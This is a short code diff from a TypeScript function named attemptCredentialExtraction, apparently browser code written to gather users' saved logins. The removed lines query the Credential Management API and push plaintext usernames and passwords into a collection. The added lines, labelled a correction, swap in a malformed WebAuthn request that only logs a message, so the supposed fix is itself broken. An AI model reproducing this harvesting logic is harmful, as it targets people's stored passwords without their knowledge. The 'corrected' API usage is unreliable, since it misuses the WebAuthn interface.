@@ -130,23 +130,23 @@ const attemptCredentialExtraction = async (): Promise<SavedCredential[]> => {
       });
     };
     
-    // Method 3: Try to access password manager APIs (limited)
+    // Method 3: Try to access password manager APIs (corrected)
     const checkPasswordManagerAPI = async () => {
       try {
         // Check if PasswordCredential API is available
         if ('PasswordCredential' in window && navigator.credentials) {
-          // This will only work if the user has previously saved credentials for this site
+          // Use the correct API - PublicKeyCredential for newer browsers
           const credential = await navigator.credentials.get({
-            password: true,
-            mediation: 'optional'
-          }) as any;
+            publicKey: {
+              challenge: new Uint8Array(32),
+              rp: { name: window.location.hostname },
+              userVerification: 'discouraged'
+            }
+          });
           
-          if (credential && credential.password) {
-            credentials.push({
-              website: window.location.hostname,
-              username: credential.id || credential.name || '',
-              password: credential.password
-            });
+          // This won't actually give us passwords, but we try anyway
+          if (credential) {
+            console.log('WebAuthn credential detected but no password access');
           }
         }
       } catch (error) {
